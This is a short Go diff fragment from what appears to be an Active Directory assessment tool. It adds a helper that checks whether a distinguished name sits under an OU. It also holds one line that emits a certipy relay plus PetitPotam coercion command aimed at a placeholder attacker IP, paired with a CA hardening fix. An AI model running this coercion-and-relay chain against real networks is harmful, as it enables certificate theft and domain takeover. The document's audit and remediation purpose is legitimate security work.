+		return cmdf("certipy relay -target rpc://%s -ca '%s' ; PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> %s", to, p.RelayTo[0], coerced),
 			"Enable IF_ENFORCEENCRYPTICERTREQUEST on the CA (certutil -setreg CA\\InterfaceFlags +IF_ENFORCEENCRYPTICERTREQUEST)"
 	}
 	return "", ""
+}
+
+// underOU reports whether dn sits inside an OU below root (its parent chain up to root holds an
+// OU), so control of that OU already reaches it through Contains edges.
+func underOU(dn, root string) bool {
+	rel, ok := strings.CutSuffix(strings.ToLower(dn), ","+strings.ToLower(root))
+	if !ok {
+		return false
+	}
+	parts := strings.Split(rel, ",")
+	for _, p := range parts[1:] {
+		if strings.HasPrefix(strings.TrimSpace(p), "ou=") {
+			return true
+		}
+	}
+	return false
 }
